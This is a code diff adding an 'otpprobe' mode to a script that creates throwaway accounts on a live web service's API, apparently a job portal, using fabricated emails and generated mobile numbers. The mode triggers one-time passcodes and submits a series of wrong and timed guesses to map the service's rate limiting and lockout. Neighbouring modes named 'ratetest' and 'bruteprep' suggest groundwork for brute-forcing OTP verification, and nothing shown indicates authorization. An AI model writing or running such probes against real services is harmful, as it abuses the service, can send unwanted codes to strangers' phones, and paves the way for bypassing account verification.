@@ -215,6 +215,33 @@ if (MODE === 'check') {
   }
   console.log('RESULT ratetest final counts=' + JSON.stringify(counts));
   console.log('RATETEST_DONE');
+} else if (MODE === 'otpprobe') {
+  const tag = `${Date.now().toString().slice(-7)}${Math.floor(Math.random() * 90 + 10)}`;
+  const mobile = `9${tag}00`.slice(0, 10);
+  const created = await api(`${RESMAN}/account`, {
+    method: 'POST', headers: H309,
+    body: { name: 'Sap Probe Test', email: `sap.probe.${tag}@gmail.com`, password: 'Campus@2027', mobile, userType: 'fresher', cityId: '17', isFresher: true },
+  });
+  console.log('RESULT create ' + created.status + ' userId=' + created.json?.userId);
+  if (!created.cookie.includes('nauk_at')) process.exit(1);
+  const cookie = created.cookie;
+  const t0 = Date.now();
+  const gen = await api(`${RESMAN}/users/self/generate-otp?mobile=${mobile}`, { method: 'POST', headers: H309, cookie, body: {} });
+  console.log('RESULT otpgen ' + gen.status + ' at=' + Math.round((Date.now() - t0) / 1000) + 's body=' + gen.text.slice(0, 200));
+  const wrong = ['0000', '0001', '0002', '0003', '0004', '0005'];
+  for (let i = 0; i < wrong.length; i++) {
+    const r = await api(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: H309, cookie, body: { otp: wrong[i], mobile } });
+    console.log('RESULT probe t=' + Math.round((Date.now() - t0) / 1000) + 's try=' + wrong[i] + ' status=' + r.status + ' body=' + r.text.slice(0, 220).replace(/\s+/g, ' '));
+    await sleep(1000);
+  }
+  for (const target of [30, 60, 90, 120, 180, 240, 300]) {
+    const waitMs = target * 1000 - (Date.now() - t0);
+    if (waitMs > 0) await sleep(waitMs);
+    const code = '001' + target;
+    const r = await api(`${RESMAN}/users/self/verify-mobile`, { method: 'POST', headers: H309, cookie, body: { otp: code, mobile } });
+    console.log('RESULT probe t=' + Math.round((Date.now() - t0) / 1000) + 's try=' + code + ' status=' + r.status + ' body=' + r.text.slice(0, 220).replace(/\s+/g, ' '));
+  }
+  console.log('OTPPROBE_DONE');
 } else if (MODE === 'bruteprep') {
   const tag = `${Date.now().toString().slice(-7)}${Math.floor(Math.random() * 90 + 10)}`;
   const mobile = `9${tag}00`.slice(0, 10);
